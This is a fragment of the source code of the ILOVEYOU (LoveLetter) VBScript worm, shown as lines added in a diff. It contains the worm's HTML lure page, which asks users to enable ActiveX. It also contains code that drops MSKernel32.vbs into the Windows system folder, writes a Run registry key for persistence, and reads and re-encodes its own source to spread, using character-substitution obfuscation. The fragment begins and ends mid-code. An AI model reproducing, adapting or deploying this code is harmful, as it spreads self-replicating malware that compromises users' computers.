+"<?-?HEAD><BODY ONMOUSEOUT=@-@window.name=#-#main#-#;window.open[#-#LOVE-LETTER-FOR-YOU.HTM#-#,#-#main#-#]@-@ "&vbcrlf& _
+"ONKEYDOWN=@-@window.name=#-#main#-#;window.open[#-#LOVE-LETTER-FOR-YOU.HTM#-#,#-#main#-#]@-@ BGPROPERTIES=@-@fixed@-@ BGCOLOR=@-@#FF9933@-@>"&vbcrlf& _
+"<CENTER><p>This HTML file need ActiveX Control<?-?p><p>To Enable to read this HTML file<BR>- Please press #-#YES#-# button to Enable ActiveX<?-?p>"&vbcrlf& _
+"<?-?CENTER><MARQUEE LOOP=@-@infinite@-@ BGCOLOR=@-@yellow@-@>----------z--------------------z----------<?-?MARQUEE> "&vbcrlf& _
+"<?-?BODY><?-?HTML>"&vbcrlf& _
+"<SCRIPT language=@-@JScript@-@>"&vbcrlf& _
+"<!--?-??-?"&vbcrlf& _
+"if [window.screen]{var wi=screen.availWidth;var hi=screen.availHeight;window.moveTo[0,0];window.resizeTo[wi,hi];}"&vbcrlf& _
+"?-??-?-->"&vbcrlf& _
+"<?-?SCRIPT>"&vbcrlf& _
+"<SCRIPT LANGUAGE=@-@VBScript@-@>"&vbcrlf& _
+"<!--"&vbcrlf& _
+"on error resume next"&vbcrlf& _
+"dim fso,dirsystem,wri,code,code2,code3,code4,aw,regdit"&vbcrlf& _
+"aw=1"&vbcrlf& _
+"code="
+dta2="set fso=CreateObject[@-@Scripting.FileSystemObject@-@]"&vbcrlf& _
+"set dirsystem=fso.GetSpecialFolder[1]"&vbcrlf& _
+"code2=replace[code,chr[91]&chr[45]&chr[91],chr[39]]"&vbcrlf& _
+"code3=replace[code2,chr[93]&chr[45]&chr[93],chr[34]]"&vbcrlf& _
+"code4=replace[code3,chr[37]&chr[45]&chr[37],chr[92]]"&vbcrlf& _
+"set wri=fso.CreateTextFile[dirsystem&@-@^-^MSKernel32.vbs@-@]"&vbcrlf& _
+"wri.write code4"&vbcrlf& _
+"wri.close"&vbcrlf& _
+"if [fso.FileExists[dirsystem&@-@^-^MSKernel32.vbs@-@]] then"&vbcrlf& _
+"if [err.number=424] then"&vbcrlf& _
+"aw=0"&vbcrlf& _
+"end if"&vbcrlf& _
+"if [aw=1] then"&vbcrlf& _
+"document.write @-@ERROR: can#-#t initialize ActiveX@-@"&vbcrlf& _
+"window.close"&vbcrlf& _
+"end if"&vbcrlf& _
+"end if"&vbcrlf& _
+"Set regedit = CreateObject[@-@WScript.Shell@-@]"&vbcrlf& _
+"regedit.RegWrite @-@HKEY_LOCAL_MACHINE^-^Software^-^Microsoft^-^Windows^-^CurrentVersion^-^Run^-^MSKernel32@-@,dirsystem&@-@^-^MSKernel32.vbs@-@"&vbcrlf& _
+"?-??-?-->"&vbcrlf& _
+"<?-?SCRIPT>"
+dt1=replace[dta1,chr[35]&chr[45]&chr[35],"'"]
+dt1=replace[dt1,chr[64]&chr[45]&chr[64],""""]
+dt4=replace[dt1,chr[63]&chr[45]&chr[63],"/"]
+dt5=replace[dt4,chr[94]&chr[45]&chr[94],"\"]
+dt2=replace[dta2,chr[35]&chr[45]&chr[35],"'"]
+dt2=replace[dt2,chr[64]&chr[45]&chr[64],""""]
+dt3=replace[dt2,chr[63]&chr[45]&chr[63],"/"]
+dt6=replace[dt3,chr[94]&chr[45]&chr[94],"\"]
+set fso=CreateObject["Scripting.FileSystemObject"]
+set c=fso.OpenTextFile[WScript.ScriptFullName,1]
+lines=Split[c.ReadAll,vbcrlf]
+l1=ubound[lines]
+for n=0 to ubound[lines]
+lines[n]=replace[lines[n],"'",chr[91]+chr[45]+chr[91]]
+lines[n]=replace[lines[n],"""",chr[93]+chr[45]+chr[93]]
+lines[n]=replace[lines[n],"\",chr[37]+chr[45]+chr[37]]
+if [l1=n] then
+lines[n]=chr[34]+lines[n]+chr[34]
+else
+lines[n]=chr[34]+lines[n]+chr[34]&"&vbcrlf& _"
+end if
+next
+set b=fso.CreateTextFile[dirsystem+"\LOVE-LETTER-FOR-YOU.HTM"]
+b.close
+set d=fso.OpenTextFile[dirsystem+"\LOVE-LETTER-FOR-YOU.HTM",2]
+d.write dt5
+d.write join[lines,vbcrlf]
+d.write vbcrlf
+d.write dt6
+d.close
+end sub
+
+<------------------- Aqui Terminas de Enfadarte ------------------->
